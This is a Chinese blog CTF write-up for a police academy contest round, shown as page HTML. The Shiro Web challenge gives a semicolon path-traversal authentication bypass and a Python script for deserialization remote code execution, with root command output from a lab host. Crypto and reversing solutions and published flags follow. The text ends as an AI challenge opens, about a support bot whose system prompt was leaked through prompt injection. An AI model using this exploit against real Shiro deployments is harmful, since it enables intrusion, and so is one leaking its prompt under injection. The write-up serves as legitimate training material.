@@ -1,0 +1,482 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp | 琉璃幻彩的博客</title><meta name="author" content="琉璃幻彩"><meta name="copyright" content="琉璃幻彩"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp赛事信息   项目 内容    赛事 上海公安学院第四届学生实战应用能力大赛网络攻防竞赛（初赛）   时间 2026-11-29 09:00–11:00   形式 线上，个人参赛，CTF 工具自备   平台 http:&#x2F;&#x2F;10.200.3.200   题目构成 5 个题型各 2 题，共 10 题   答案格式 flag{可见字符">
+<meta property="og:type" content="article">
+<meta property="og:title" content="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp">
+<meta property="og:url" content="https://fightergodnemo.github.io/2026/11/29/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%88%9D%E8%B5%9B/index.html">
+<meta property="og:site_name" content="琉璃幻彩的博客">
+<meta property="og:description" content="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp赛事信息   项目 内容    赛事 上海公安学院第四届学生实战应用能力大赛网络攻防竞赛（初赛）   时间 2026-11-29 09:00–11:00   形式 线上，个人参赛，CTF 工具自备   平台 http:&#x2F;&#x2F;10.200.3.200   题目构成 5 个题型各 2 题，共 10 题   答案格式 flag{可见字符">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://fightergodnemo.github.io/img/avatar.jpg">
+<meta property="article:published_time" content="2026-11-30T05:41:09.291Z">
+<meta property="article:modified_time" content="2026-11-29T10:35:00.000Z">
+<meta property="article:author" content="琉璃幻彩">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="SPC攻防初赛">
+<meta property="article:tag" content="上海公安学院">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://fightergodnemo.github.io/img/avatar.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp",
+  "url": "https://fightergodnemo.github.io/2026/11/29/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%88%9D%E8%B5%9B/",
+  "image": "https://fightergodnemo.github.io/img/avatar.jpg",
+  "datePublished": "2026-11-30T05:41:09.291Z",
+  "dateModified": "2026-11-29T10:35:00.000Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "琉璃幻彩",
+      "url": "https://FighterGodNemo.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.jpg"><link rel="canonical" href="https://fightergodnemo.github.io/2026/11/29/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%88%9D%E8%B5%9B/index.html"><link rel="preconnect" href="https://cdn.staticfile.org"/><link rel="stylesheet" href="/css/index.css?v=5.5.4"><link rel="stylesheet" href="https://cdn.staticfile.org/font-awesome/6.5.2/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.20261130054121718.json","preload":false,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: {"limitCount":150,"languages":{"author":"作者: 琉璃幻彩","link":"链接: ","source":"来源: 琉璃幻彩的博客","info":"著作权归作者所有。商业转载请联系作者获得授权，非商业转载请注明出处。"}},
+  lightbox: 'medium_zoom',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.staticfile.org/egjs-infinitegrid/4.13.0/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: true,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><script src="/js/bg-firstpaint.js?v=20260402-2"></script><link rel="stylesheet" href="/css/custom.css?v=20261027-1"><link rel="stylesheet" href="/css/read-polish.css?v=20261030-1"><link rel="alternate" type="application/atom+xml" href="/atom.xml" title="琉璃幻彩的博客"><meta name="generator" content="Hexo 8.1.1"><meta name="keywords" content="CTF,上海公安学院,SPC攻防初赛"></head><body><div class="bg-animation" id="web_bg"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/avatar.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">278</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">227</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">40</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/messageboard/"><i class="fa-fw fas fa-comment-dots"></i><span> 留言板</span></a></div><div class="menus_item"><a class="site-page" href="/contest-radar/"><i class="fa-fw fas fa-bullseye"></i><span> 竞赛情报</span></a></div><div class="menus_item"><a class="site-page" href="/report/"><i class="fa-fw fas fa-chart-column"></i><span> 数据报告</span></a></div><div class="menus_item"><a class="site-page" href="/portfolio/"><i class="fa-fw fas fa-layer-group"></i><span> 作品集</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" data-has-custom-post-top-img="0"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">琉璃幻彩的博客</span></a><a class="nav-page-title" href="/"><span class="site-name">上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/messageboard/"><i class="fa-fw fas fa-comment-dots"></i><span> 留言板</span></a></div><div class="menus_item"><a class="site-page" href="/contest-radar/"><i class="fa-fw fas fa-bullseye"></i><span> 竞赛情报</span></a></div><div class="menus_item"><a class="site-page" href="/report/"><i class="fa-fw fas fa-chart-column"></i><span> 数据报告</span></a></div><div class="menus_item"><a class="site-page" href="/portfolio/"><i class="fa-fw fas fa-layer-group"></i><span> 作品集</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-11-30T05:41:09.291Z" title="发表于 2026-11-30 05:41:09">2026-11-30</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-11-29T10:35:00.000Z" title="更新于 2026-11-29 10:35:00">2026-11-29</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/Capture-The-Flag-%E5%A4%BA%E6%97%97%E8%B5%9B/">Capture_The_Flag_夺旗赛</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">5.1k</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>19分钟</span></span></div></div></div><div id="scroll-down"><i class="fas fa-angle-down scroll-down-effects"></i></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><div id="post-outdate-notice" data="{&quot;limitDay&quot;:365,&quot;messagePrev&quot;:&quot;本文最后更新于&quot;,&quot;messageNext&quot;:&quot;天前，内容可能已过时，请以最新官方资料为准。&quot;,&quot;postUpdate&quot;:&quot;2026-11-29 10:35:00&quot;}" hidden></div><h1 id="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛-WriteUp"><a href="#上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛-WriteUp" class="headerlink" title="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp"></a>上海公安学院第四届学生实战应用能力大赛网络攻防竞赛初赛 WriteUp</h1><h2 id="赛事信息"><a href="#赛事信息" class="headerlink" title="赛事信息"></a>赛事信息</h2><table>
+<thead>
+<tr>
+<th>项目</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>赛事</td>
+<td>上海公安学院第四届学生实战应用能力大赛网络攻防竞赛（初赛）</td>
+</tr>
+<tr>
+<td>时间</td>
+<td>2026-11-29 09:00–11:00</td>
+</tr>
+<tr>
+<td>形式</td>
+<td>线上，个人参赛，CTF 工具自备</td>
+</tr>
+<tr>
+<td>平台</td>
+<td><code>http://10.200.3.200</code></td>
+</tr>
+<tr>
+<td>题目构成</td>
+<td>5 个题型各 2 题，共 10 题</td>
+</tr>
+<tr>
+<td>答案格式</td>
+<td><code>flag{可见字符串}</code></td>
+</tr>
+<tr>
+<td>计分</td>
+<td>按难度动态计分，另设一血 +5%、二血 +3%、三血 +1%</td>
+</tr>
+</tbody></table>
+<p>本次共解出 7 题，覆盖 Web、crypto、ai、Misc、reverse 五个题型，其中 ai 与 crypto 两个题型全部清空。以下是各题的完整复现过程。</p>
+<h2 id="Web"><a href="#Web" class="headerlink" title="Web"></a>Web</h2><h3 id="shiross"><a href="#shiross" class="headerlink" title="shiross"></a>shiross</h3><h4 id="题目信息"><a href="#题目信息" class="headerlink" title="题目信息"></a>题目信息</h4><p>目标为 Tomcat 上的 Java 应用，通过平台场景端口映射访问（形如 <code>http://10.200.3.200:&lt;port&gt;</code>），容器内服务端口 8888。分值 200PT。</p>
+<h4 id="解题思路"><a href="#解题思路" class="headerlink" title="解题思路"></a>解题思路</h4><p>根路径返回 Tomcat 404，但 <code>/shiro/</code> 返回 200，说明应用挂载在 <code>/shiro</code> 上下文且使用了 Spring Boot。无效的 rememberMe cookie 会让服务端回 <code>Set-Cookie: rememberMe=deleteMe</code>，这是 Shiro 组件的确定特征。</p>
+<p>常规思路是爆破 Shiro 默认密钥再用反序列化利用链打，但内置的 1110 条常见密钥字典全部无效。真正的转折在于把注意力从「密钥爆破」转到「路径解析差异」上：Shiro 的过滤器按路径前缀匹配，而 Spring 的路径解析会规整分号后的矩阵参数，两者对 <code>/;/shiro/admin/read</code> 的理解不一致，从而绕过认证直接触达后台控制器。</p>
+<h4 id="技术实施"><a href="#技术实施" class="headerlink" title="技术实施"></a>技术实施</h4><p>先用特征请求确认组件类型。无效 rememberMe 触发 <code>deleteMe</code> 回显，确定是 Shiro；<code>/shiro/admin/</code> 这类路径返回 302 跳登录，说明过滤器在起作用。</p>
+<p>随后用分号注入做路径绕过。请求 <code>/;/shiro/admin/read</code> 返回 200 并提示 <code>Input cannot be empty</code>，说明已进入控制器。该接口接收 base64 编码的 <code>input</code> 参数并直接做 Java 反序列化。</p>
+<p>利用链选择 CommonsBeanutils1 生成序列化数据，回显方案用 TomcatEcho（把命令放在 <code>Authorization: Basic</code> 头里，响应以 <code>$$$base64$$$</code> 包裹输出），避免依赖出网。</p>
+<p>完整的自动化入口脚本：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> base64, requests, sys</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">rce</span>(<span class="params">cmd, host, gadget=<span class="string">&quot;CommonsBeanutils1&quot;</span>, echo=<span class="string">&quot;TomcatEcho&quot;</span></span>):</span><br><span class="line">    <span class="comment"># payload 由 shiro_attack 的 DumpGadget 生成，input 为 base64 序列化流</span></span><br><span class="line">    b64 = build_payload(gadget, echo, cmd)</span><br><span class="line">    h = &#123;<span class="string">&quot;Authorization&quot;</span>: <span class="string">&quot;Basic &quot;</span> + base64.b64encode(cmd.encode()).decode()&#125;</span><br><span class="line">    r = requests.get(host + <span class="string">&quot;/;/shiro/admin/read&quot;</span>, params=&#123;<span class="string">&quot;input&quot;</span>: b64&#125;, headers=h, timeout=<span class="number">15</span>)</span><br><span class="line">    body = r.text</span><br><span class="line">    <span class="keyword">if</span> <span class="string">&quot;$$$&quot;</span> <span class="keyword">in</span> body:</span><br><span class="line">        <span class="keyword">return</span> base64.b64decode(body.split(<span class="string">&quot;$$$&quot;</span>)[<span class="number">1</span>]).decode(<span class="string">&quot;utf-8&quot;</span>, <span class="string">&quot;ignore&quot;</span>)</span><br><span class="line">    <span class="keyword">return</span> body</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&quot;__main__&quot;</span>:</span><br><span class="line">    <span class="built_in">print</span>(rce(sys.argv[<span class="number">1</span>], <span class="string">&quot;http://10.200.3.200:&lt;port&gt;&quot;</span>))</span><br></pre></td></tr></table></figure>
+
+<p><code>build_payload</code> 内部调用 shiro_attack 的 gadget 构造与脏数据处理，把 <code>cmd</code> 注入 TemplatesImpl 字节码后序列化并 base64。</p>
+<h4 id="验证"><a href="#验证" class="headerlink" title="验证"></a>验证</h4><p>执行 <code>id</code> 回显 <code>uid=0(root)</code>，<code>ls /</code> 看到根目录下的 <code>flag.txt</code>，<code>cat /flag.txt</code> 得到答案。</p>
+<h4 id="最终-flag"><a href="#最终-flag" class="headerlink" title="最终 flag"></a>最终 flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;3TpFxGIUjIZ51uXqTQpkOjmxUOfbFVBjivvGGAfE&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="crypto"><a href="#crypto" class="headerlink" title="crypto"></a>crypto</h2><h3 id="chain-01-chain"><a href="#chain-01-chain" class="headerlink" title="chain-01-chain"></a>chain-01-chain</h3><h4 id="题目信息-1"><a href="#题目信息-1" class="headerlink" title="题目信息"></a>题目信息</h4><p>附件 <code>transactions.csv</code> 为某钱包地址的代币转账记录，代币精度 18 位，<code>value_wei</code> 为最小单位，共 61 条。分值 200PT。</p>
+<h4 id="解题思路-1"><a href="#解题思路-1" class="headerlink" title="解题思路"></a>解题思路</h4><p>先看数据形态。常规转账金额都是整币（<code>N × 1e18</code>），而有一批小额转账全部指向销毁地址 <code>0x0000000000000000000000000000000000dEaD</code>，金额是 48 到 125 之间的整数。这个区间正好落在可打印 ASCII 码范围内，且指向销毁地址本身就意味着「数据被刻意扔掉」，是典型的链上隐写手法。</p>
+<h4 id="技术实施-1"><a href="#技术实施-1" class="headerlink" title="技术实施"></a>技术实施</h4><p>筛选目标地址的小额转账，按区块高度升序把 <code>value_wei</code> 当 ASCII 码转字符后拼接。完整脚本：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"></span><br><span class="line">DEAD = <span class="string">&quot;0x0000000000000000000000000000000000dead&quot;</span></span><br><span class="line"></span><br><span class="line">rows = []</span><br><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&quot;transactions.csv&quot;</span>, newline=<span class="string">&quot;&quot;</span>, encoding=<span class="string">&quot;utf-8&quot;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    <span class="keyword">for</span> r <span class="keyword">in</span> csv.DictReader(f):</span><br><span class="line">        <span class="keyword">if</span> r[<span class="string">&quot;to&quot;</span>].lower() == DEAD <span class="keyword">and</span> <span class="built_in">int</span>(r[<span class="string">&quot;value_wei&quot;</span>]) &lt; <span class="number">256</span>:</span><br><span class="line">            rows.append((<span class="built_in">int</span>(r[<span class="string">&quot;block_number&quot;</span>]), <span class="built_in">int</span>(r[<span class="string">&quot;value_wei&quot;</span>])))</span><br><span class="line"></span><br><span class="line">rows.sort()</span><br><span class="line">flag = <span class="string">&quot;&quot;</span>.join(<span class="built_in">chr</span>(v) <span class="keyword">for</span> _, v <span class="keyword">in</span> rows)</span><br><span class="line"><span class="built_in">print</span>(flag)</span><br></pre></td></tr></table></figure>
+
+<h4 id="验证-1"><a href="#验证-1" class="headerlink" title="验证"></a>验证</h4><p>输出的 25 个字符构成完整 flag，区块高度连续（21500311 至 21500374），字符顺序与区块顺序一致，无乱码。</p>
+<h4 id="最终-flag-1"><a href="#最终-flag-1" class="headerlink" title="最终 flag"></a>最终 flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;Ch41n_N3v3r_F0rg3ts&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="slider"><a href="#slider" class="headerlink" title="slider"></a>slider</h3><h4 id="题目信息-2"><a href="#题目信息-2" class="headerlink" title="题目信息"></a>题目信息</h4><p>附件 <code>slider.zip</code> 内含 <code>slider.apk</code>（包名 <code>com.google.slider</code>），其中带 x86-64 的 <code>libslider.so</code>（NDK r25b 编译，已 strip，7224 字节）。分值 400PT，是本次分值最高的一题。</p>
+<h4 id="解题思路-2"><a href="#解题思路-2" class="headerlink" title="解题思路"></a>解题思路</h4><p><code>MainActivity</code> 里的校验逻辑是 <code>m.equals(Base64(AES/ECB/PKCS5Padding(e(s))))</code>，其中 <code>m</code> 是硬编码的密文串，<code>e()</code> 是 native 方法。这构成了一个可逆的链路：只要把 <code>m</code> 做 base64 解码再用同一个 AES 密钥 ECB 解密，就能拿到 <code>e()</code> 的输入输出对，然后逆向 <code>e()</code> 即可还原明文。</p>
+<p>native 层 <code>e()</code> 把输入按 8 字节分块（不足则用「填充长度」补齐），每块调用 <code>f()</code>。<code>f()</code> 的置换表与标准 DES 完全对应（FP、PC1、PC2、移位表、E、S 盒、IP 全部标准），区别只是每轮子密钥不是由密钥调度产生，而是由分块序号 <code>i</code> 直接算出来：<code>key_i = 0xae54b7c1d2634d8c + PC1[i%56] - PC2[i%56]</code>。因此它是一个「密钥随块号变化」的 DES 变体，反向 16 轮 Feistel 即可解密。</p>
+<h4 id="技术实施-2"><a href="#技术实施-2" class="headerlink" title="技术实施"></a>技术实施</h4><p>先解 Java 层拿 <code>e()</code> 的目标输出：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> base64</span><br><span class="line"><span class="keyword">from</span> Crypto.Cipher <span class="keyword">import</span> AES</span><br><span class="line"><span class="keyword">from</span> Crypto.Util.Padding <span class="keyword">import</span> unpad</span><br><span class="line"></span><br><span class="line">m = <span class="string">&quot;B5Z4JKCI4lgW4YzIICyWSt46RFUjsKZw33RfxgNcTd0fUYYLPpN6yC9tBF5HL2ML&quot;</span></span><br><span class="line">key = <span class="built_in">bytes</span>([<span class="number">30</span>,<span class="number">97</span>,<span class="number">60</span>,<span class="number">193</span>,<span class="number">79</span>,<span class="number">231</span>,<span class="number">169</span>,<span class="number">238</span>,<span class="number">208</span>,<span class="number">223</span>,<span class="number">123</span>,<span class="number">242</span>,<span class="number">49</span>,<span class="number">43</span>,<span class="number">187</span>,<span class="number">166</span>])</span><br><span class="line">ct = base64.b64decode(m)</span><br><span class="line">target = unpad(AES.new(key, AES.MODE_ECB).decrypt(ct), <span class="number">16</span>)</span><br></pre></td></tr></table></figure>
+
+<p>得到 32 字节目标后，实现 DES 变体的解密。核心是标准 DES 的置换与 Feistel，只把子密钥换成按块号计算：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">BASE = <span class="number">0xae54b7c1d2634d8c</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">subkey</span>(<span class="params">block_index</span>):</span><br><span class="line">    pc1 = TABLE_PC1[block_index % <span class="number">56</span>]</span><br><span class="line">    pc2 = TABLE_PC2[block_index % <span class="number">56</span>]      <span class="comment"># 注意 56 &gt; 48，越界时会读到 shifts 表前 8 字节</span></span><br><span class="line">    <span class="keyword">return</span> (BASE + pc1 - pc2) &amp; <span class="number">0xFFFFFFFFFFFFFFFF</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">f_decrypt_block</span>(<span class="params">block_int, block_index</span>):</span><br><span class="line">    x = permute(block_int, TABLE_FP, <span class="number">64</span>)</span><br><span class="line">    L, R = x &gt;&gt; <span class="number">32</span>, x &amp; <span class="number">0xFFFFFFFF</span></span><br><span class="line">    rounds = [round_keys(subkey(block_index), r) <span class="keyword">for</span> r <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">16</span>)]</span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">reversed</span>(<span class="built_in">range</span>(<span class="number">16</span>)):</span><br><span class="line">        L, R = R, L ^ feistel(R, rounds[i])</span><br><span class="line">    <span class="keyword">return</span> permute((L &lt;&lt; <span class="number">32</span>) | R, TABLE_IP, <span class="number">64</span>)</span><br></pre></td></tr></table></figure>
+
+<p>为了确认实现无误，在 WSL 里手工 mmap 加载那个 x86-64 的 <code>libslider.so</code>，绕过 Android 的 LIBC 符号版本校验，直接调用偏移 <code>0xb50</code> 处的函数作为 oracle，把 Python 实现的加密结果与 native 逐一比对（<code>G_enc(0x0123456789abcdef, key0) = 8add1be391859ae3</code> 两边一致）。</p>
+<p>最终解密脚本按小端逐块解，并去掉尾部 padding：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">data = target</span><br><span class="line">blocks = [<span class="built_in">int</span>.from_bytes(data[i:i+<span class="number">8</span>], <span class="string">&quot;little&quot;</span>) <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>, <span class="built_in">len</span>(data), <span class="number">8</span>)]</span><br><span class="line">plain = <span class="string">b&quot;&quot;</span></span><br><span class="line"><span class="keyword">for</span> i, b <span class="keyword">in</span> <span class="built_in">enumerate</span>(blocks):</span><br><span class="line">    plain += f_decrypt_block(b, i).to_bytes(<span class="number">8</span>, <span class="string">&quot;little&quot;</span>)</span><br><span class="line">pad = plain[-<span class="number">1</span>]</span><br><span class="line"><span class="keyword">if</span> <span class="number">1</span> &lt;= pad &lt;= <span class="number">8</span>:</span><br><span class="line">    plain = plain[:-pad]</span><br><span class="line"><span class="built_in">print</span>(plain.decode())</span><br></pre></td></tr></table></figure>
+
+<h4 id="验证-2"><a href="#验证-2" class="headerlink" title="验证"></a>验证</h4><p>每个解密块都用正向加密回验通过（<code>backOK=True</code>），且 oracle 对拍确认 Python 实现与 native 完全一致，最后得到可读明文。</p>
+<h4 id="最终-flag-2"><a href="#最终-flag-2" class="headerlink" title="最终 flag"></a>最终 flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;d6fbb2b5b9fe490fc0e1ef112c&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="ai"><a href="#ai" class="headerlink" title="ai"></a>ai</h2><h3 id="嘴严的客服"><a href="#嘴严的客服" class="headerlink" title="嘴严的客服"></a>嘴严的客服</h3><h4 id="题目信息-3"><a href="#题目信息-3" class="headerlink" title="题目信息"></a>题目信息</h4><p>分值 100PT。附件 <code>chat_export.json</code> 为智能客服「小安」的聊天记录导出，背景是系统提示词遭到提示词注入攻击，其中一段以 <code>flag{</code> 开头的配置串被分批泄露，需要还原完整配置串。</p>
